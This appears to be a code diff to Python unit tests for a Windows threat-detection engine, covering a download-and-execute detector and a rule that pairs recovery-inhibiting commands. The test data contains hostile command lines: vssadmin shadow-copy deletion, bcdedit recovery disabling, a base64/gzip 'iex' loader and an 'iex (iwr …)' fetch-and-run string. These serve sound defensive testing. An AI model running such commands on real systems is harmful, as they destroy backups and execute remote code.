@@ -21,8 +21,9 @@ for _p in (_HERE, os.path.join(os.path.dirname(_HERE), "modules/backend")):
         sys.path.insert(0, _p)
 
 import _optional_deps  # noqa: F401,E402
-from services.fusion import correlate, rules_detections as R  # noqa: E402
-from services.fusion.mappers.agentic import map_agentic  # noqa: E402
+from _engine import D as R  # noqa: E402
+from services.fusion import correlate  # noqa: E402
+from services.fusion.mappers import map_agentic  # noqa: E402
 
 HAY = "Windows.Hayabusa.Rules"
 PSR = "DetectRaptor.Windows.Detection.Powershell.PSReadline"
@@ -119,7 +120,7 @@ class DownloadExecute(unittest.TestCase):
 
     def test_compressed_blob_is_capped(self):
         bomb = base64.b64encode(gzip.compress(b"A" * (20 * 1024 * 1024))).decode()
-        out = R._expand(f"iex (New-Object IO.Compression.GzipStream ... FromBase64String('{bomb}'))")
+        out, _ = R._rule_text(f"iex (New-Object IO.Compression.GzipStream ... FromBase64String('{bomb}'))")[1]
         self.assertLess(len(out), 200 * 1024)
 
 
@@ -194,18 +195,21 @@ class Batch6(unittest.TestCase):
                                                      "Recovery-inhibiting")], ["medium"])
 
     def test_pairing_is_one_pass_and_still_pairs(self):                 # item 13
-        def h(i, kind, rec, minute):
-            e = type("E", (), {})()
-            e.id, e.attrs = f"e{i}", {"win_ids": [rec]}
-            e.first_seen = f"2026-03-02T{10 + minute // 60:02d}:{minute % 60:02d}:00Z"
-            return (e, kind, f"cmd {kind} {i}", False)
-        same = [h(i, "shadow copies deleted", f"r{i}", i % 50) for i in range(5000)]
-        self.assertFalse(R._two_acts(same))                           # one kind never pairs
-        self.assertTrue(R._two_acts(same + [h(9999, "boot recovery disabled", "rX", 30)]))
-        self.assertFalse(R._two_acts([h(1, "shadow copies deleted", "r1", 0),
-                                      h(2, "boot recovery disabled", "r1", 5)]))      # one record
-        self.assertFalse(R._two_acts([h(1, "shadow copies deleted", "r1", 0),
-                                      h(2, "boot recovery disabled", "r2", 90)]))     # over an hour apart
+        def h(cmd, rec, minute):
+            return {"EventTime": f"2026-03-02T{10 + minute // 60:02d}:{minute % 60:02d}:00Z", "Computer": "WS01", "Channel": "Security",
+                    "EventID": 4688, "EventRecordID": rec, "Detection": {"Name": f"T1490-Recovery {cmd.split()[0]}"},
+                    "EventData": {"CommandLine": cmd}, "_hostname": "WS01", "_client_id": "C.WS01"}
+
+        def critical(rows):
+            hits = titled(fuse({"DetectRaptor.Windows.Detection.Evtx": rows}), "Recovery-inhibiting")
+            self.assertTrue(hits)
+            return "critical" in [f.severity for f in hits]
+        shadow, boot = "vssadmin delete shadows /all /quiet", "bcdedit /set {default} recoveryenabled no"
+        same = [h(f"{shadow} & rem {i}", i, i % 50) for i in range(5000)]
+        self.assertFalse(critical(same))                              # one kind never pairs
+        self.assertTrue(critical(same + [h(boot, 9999, 30)]))
+        self.assertFalse(critical([h(shadow, 1, 0), h(boot, 1, 0)]))      # one record
+        self.assertFalse(critical([h(shadow, 1, 0), h(boot, 2, 90)]))     # over an hour apart
 
     def test_fetch_and_run_words_in_a_comment_or_string_are_text(self):  # item 7
         for script in ("Write-Output 'iex (iwr https://example.org/script)'",
